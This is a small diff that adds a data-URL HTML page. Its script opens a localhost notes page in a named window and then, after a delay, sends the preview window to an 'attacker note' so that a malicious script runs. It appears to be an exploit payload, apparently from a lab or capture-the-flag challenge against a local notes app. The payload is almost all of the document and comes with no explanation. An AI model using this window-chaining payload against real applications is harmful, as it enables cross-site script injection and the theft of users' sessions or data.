@@ -1,0 +1,9 @@
+data:text/html,
+<html><body>
+<script>
+  // open the notes page in a SAME-ORIGIN named window
+  window.open("http://localhost:3000/notes", "adminWin");
+  // after a short delay navigate THIS (preview) window to attacker note so the malicious script runs
+  setTimeout(function(){ location = "http://localhost:3000/note/test/4"; }, 1000);
+</script>
+</body></html>
